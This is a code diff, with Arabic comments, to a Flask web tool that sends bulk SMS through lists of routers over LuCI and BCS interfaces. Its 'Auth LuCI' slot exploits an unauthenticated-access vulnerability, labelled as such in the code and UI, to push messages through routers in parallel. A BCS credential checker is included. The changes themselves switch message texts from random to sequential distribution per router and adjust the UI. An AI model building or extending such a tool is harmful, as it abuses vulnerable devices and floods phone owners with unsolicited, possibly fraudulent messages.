@@ -5,6 +5,8 @@ As3ad Platform - Router SMS Sender (10 Slots, 3 Sections + Auth LuCI)
 LuCI: 1-3 (send) + 4-6 (test) + 10 (Auth LuCI - unauth vulnerability)
 BCS : 7 (send) + 8 (test)
 CHK : 9 (فحص BCS)
+- توزيع النصوص تسلسلي (router1→text0, router2→text1, ...) بدل عشوائي
+- يدعم DATA_DIR (Persistent Disk)
 """
 
 import os
@@ -221,8 +223,9 @@ def send_sms(session, protocol, host, port, phone, text):
     except Exception as e:
         return False, str(e)[:120]
 
-def process_luci_router(target, messages_per_ip, phone_getter, texts_list,
+def process_luci_router(target, messages_per_ip, phone_getter, text_getter,
                         delay_min, delay_max, stop_event):
+    """معالجة راوتر — النصوص تُسحب من text_getter() (تسلسلي)"""
     full = normalize_target(target)
     if not full:
         return False, "INVALID TARGET"
@@ -244,7 +247,7 @@ def process_luci_router(target, messages_per_ip, phone_getter, texts_list,
         if stop_event.is_set():
             break
         phone = phone_getter()
-        text = random.choice(texts_list)
+        text = text_getter()
         ok, _ = send_sms(session, protocol, host, port, phone, text)
         if ok:
             success_count += 1
@@ -345,7 +348,7 @@ def parse_bcs_target(line):
             return host.strip(), None
     return line, None
 
-def process_bcs_router(target, phone_getter, texts_list, messages_per_ip,
+def process_bcs_router(target, phone_getter, text_getter, messages_per_ip,
                        username, password, delay_min, delay_max, stop_event):
     host, port = parse_bcs_target(target)
     if not host:
@@ -358,7 +361,7 @@ def process_bcs_router(target, phone_getter, texts_list, messages_per_ip,
         if stop_event.is_set():
             break
         number = phone_getter()
-        text = random.choice(texts_list)
+        text = text_getter()
         if router.send_sms(number, text):
             success_count += 1
         if stop_event.wait(random.uniform(delay_min, delay_max)):
@@ -482,10 +485,8 @@ class StrictBCSRouter:
             pass
         return True
 
-# ====================== Auth LuCI (Slot 10) — Unauth Vulnerability ======================
+# ====================== Auth LuCI (Slot 10) ======================
 class FullyUnauthSMS:
-    """نسخة مبسطة من السكربت — silent، ترجع bool، مع quick_probe"""
-
     def __init__(self, target, phone, message, timeout=13):
         self.target = target.rstrip("/")
         if not self.target.startswith(("http://", "https://")):
@@ -620,7 +621,6 @@ class FullyUnauthSMS:
 
 def _run_auth_flow(url, phone, texts_list, messages_per_ip,
                    delay_min, delay_max, timeout, stop_event):
-    """تشغيل كامل التدفق على URL واحد. يرجع (ok, msg, sent_count)"""
     if not texts_list:
         return False, "NO TEXTS", 0
 
@@ -642,7 +642,6 @@ def _run_auth_flow(url, phone, texts_list, messages_per_ip,
         if tool.send_after_force():
             sent = 1
 
-    # رسائل إضافية إذا نجحت الأولى
     while sent > 0 and sent < messages_per_ip:
         if stop_event.is_set():
             break
@@ -724,6 +723,14 @@ def run_job_regular(slot, messages_per_ip, cycles, delay_min, delay_max, delay_b
         phone_idx += 1
         return p
 
+    # توزيع نص تسلسلي — Router 1 → text[0], Router 2 → text[1], ...
+    text_idx = 0
+    def next_text():
+        nonlocal text_idx
+        t = texts[text_idx % len(texts)]
+        text_idx += 1
+        return t
+
     job = current_jobs[slot]
     try:
         for cycle in range(cycles):
@@ -739,7 +746,7 @@ def run_job_regular(slot, messages_per_ip, cycles, delay_min, delay_max, delay_b
                     job["current_target"] = target
                 save_job(slot)
                 ok, msg = process_luci_router(
-                    target, messages_per_ip, next_phone, texts,
+                    target, messages_per_ip, next_phone, next_text,
                     delay_min, delay_max, stop_event
                 )
                 with job_locks[slot]:
@@ -797,6 +804,14 @@ def run_job_bcs(slot, messages_per_ip, cycles, delay_min, delay_max,
         phone_idx += 1
         return p
 
+    # توزيع نص تسلسلي
+    text_idx = 0
+    def next_text():
+        nonlocal text_idx
+        t = texts[text_idx % len(texts)]
+        text_idx += 1
+        return t
+
     job = current_jobs[slot]
     try:
         for cycle in range(cycles):
@@ -812,7 +827,7 @@ def run_job_bcs(slot, messages_per_ip, cycles, delay_min, delay_max,
                     job["current_target"] = target
                 save_job(slot)
                 ok, msg = process_bcs_router(
-                    target, next_phone, texts, messages_per_ip,
+                    target, next_phone, next_text, messages_per_ip,
                     username, password, delay_min, delay_max, stop_event
                 )
                 with job_locks[slot]:
@@ -885,10 +900,13 @@ def run_job_luci_test(slot, delay_min, delay_max):
     time.sleep(1.5)
 
     try:
+        text_idx = 0
         for i, phone in enumerate(phones):
             if job.get("stop_requested"):
                 stop_event.set(); break
-            text = random.choice(texts)
+            # توزيع نص تسلسلي — كل رقم → نصه التالي
+            text = texts[text_idx % len(texts)]
+            text_idx += 1
             ok, _ = send_sms(session, protocol, host, port, phone, text)
             with job_locks[slot]:
                 job["done"] += 1
@@ -948,10 +966,12 @@ def run_job_bcs_test(slot, delay_min, delay_max, username, password):
         return
 
     try:
+        text_idx = 0
         for i, phone in enumerate(phones):
             if job.get("stop_requested"):
                 stop_event.set(); break
-            text = random.choice(texts)
+            text = texts[text_idx % len(texts)]
+            text_idx += 1
             ok = router.send_sms(phone, text)
             with job_locks[slot]:
                 job["done"] += 1
@@ -1420,7 +1440,7 @@ textarea{min-height:90px;resize:vertical;direction:ltr;text-align:left;font-fami
       </div>
       <button class="btn btn-p" onclick="saveTexts()">💾 حفظ النصوص</button>
       <span id="textsInfo" style="margin-right:12px;font-size:13px;color:var(--muted)"></span>
-      <p class="hint">اختيار عشوائي لكل رسالة.</p>
+      <p class="hint">توزيع تسلسلي: راوتر 1 → سطر 1، راوتر 2 → سطر 2، ...</p>
     </div>
   </div>
 
@@ -1558,22 +1578,32 @@ function applySlotTypeUI(slot) {
   }
 
   document.getElementById('sendSettingsCard').style.display = isCheck ? 'none' : 'block';
-  const showSendOpts = !isCheck;
-  document.getElementById('msgPerIpField').style.display = showSendOpts ? 'block' : 'none';
-  document.getElementById('cyclesField').style.display = (showSendOpts && !isAuthLuci) ? 'block' : 'none';
-  document.getElementById('delayBetweenRoutersField').style.display = (showSendOpts && !isAuthLuci) ? 'block' : 'none';
-  document.getElementById('delayMinField').style.display = (showSendOpts && !isAuthLuci) ? 'block' : 'none';
-  document.getElementById('delayMaxField').style.display = (showSendOpts && !isAuthLuci) ? 'block' : 'none';
+
+  // الحقول لكل نوع:
+  // regular/bcs       → msgPerIp + cycles + delayRouters + delayMin + delayMax
+  // test/bcs_test     → delayMin + delayMax فقط
+  // auth_luci         → msgPerIp + delayMin + delayMax
+  // check_bcs         → لا شيء
+  const showMsgPerIp     = (type === 'regular' || type === 'bcs' || type === 'auth_luci');
+  const showCycles       = (type === 'regular' || type === 'bcs');
+  const showDelayRouters = (type === 'regular' || type === 'bcs');
+  const showDelayMsg     = !isCheck;
+
+  document.getElementById('msgPerIpField').style.display        = showMsgPerIp     ? 'block' : 'none';
+  document.getElementById('cyclesField').style.display          = showCycles       ? 'block' : 'none';
+  document.getElementById('delayBetweenRoutersField').style.display = showDelayRouters ? 'block' : 'none';
+  document.getElementById('delayMinField').style.display        = showDelayMsg     ? 'block' : 'none';
+  document.getElementById('delayMaxField').style.display        = showDelayMsg     ? 'block' : 'none';
 
   document.getElementById('activeSlotLabel').innerText = SLOT_NAMES[slot];
 
   let hint = '';
-  if (type === 'test') hint = '🔹 LuCI اختبار — راوتر واحد، كل الأرقام بالترتيب.';
-  else if (type === 'bcs_test') hint = '🔹 BCS اختبار — راوتر واحد، يوزر/باسوورد AES.';
+  if (type === 'test') hint = '🔹 LuCI اختبار — راوتر واحد، كل الأرقام بالترتيب مع تأخير بينها.';
+  else if (type === 'bcs_test') hint = '🔹 BCS اختبار — راوتر واحد، يوزر/باسوورد AES، كل الأرقام بالترتيب.';
   else if (type === 'bcs') hint = '🔹 BCS إرسال — تسلسلي، يوزر/باسوورد AES.';
   else if (type === 'auth_luci') hint = '🔹 Auth LuCI — بدون مصادقة (ثغرات). متوازي على الراوترات.';
   else if (type === 'check_bcs') hint = '';
-  else hint = '🔹 LuCI — معالجة تسلسلية.';
+  else hint = '🔹 LuCI — معالجة تسلسلية (راوتر واحد في كل مرة).';
   document.getElementById('settingsHint').innerText = hint;
 
   document.getElementById('btnDownload').innerText = (type === 'check_bcs')
@@ -1908,7 +1938,6 @@ def api_start(slot):
     if not targets:
         return jsonify({"error": "لا يوجد عناوين. احفظها أولاً"}), 400
 
-    # ============== فحص BCS (slot 9) ==============
     if slot_type == "check_bcs":
         if not HAS_CRYPTO:
             return jsonify({"error": "فحص BCS يحتاج pycryptodome"}), 500
@@ -1931,7 +1960,6 @@ def api_start(slot):
         t.start()
         return jsonify({"status": "started", "type": "check_bcs"})
 
-    # ============== Auth LuCI (slot 10) ==============
     if slot_type == "auth_luci":
         phone = (data.get("phone") or "").strip()
         if not phone:
@@ -1964,7 +1992,6 @@ def api_start(slot):
         t.start()
         return jsonify({"status": "started", "type": "auth_luci"})
 
-    # ============== باقي الأنواع تحتاج phones + texts ==============
     phones = load_lines(files["phones"])
     texts = load_lines(files["texts"])
     if not phones:
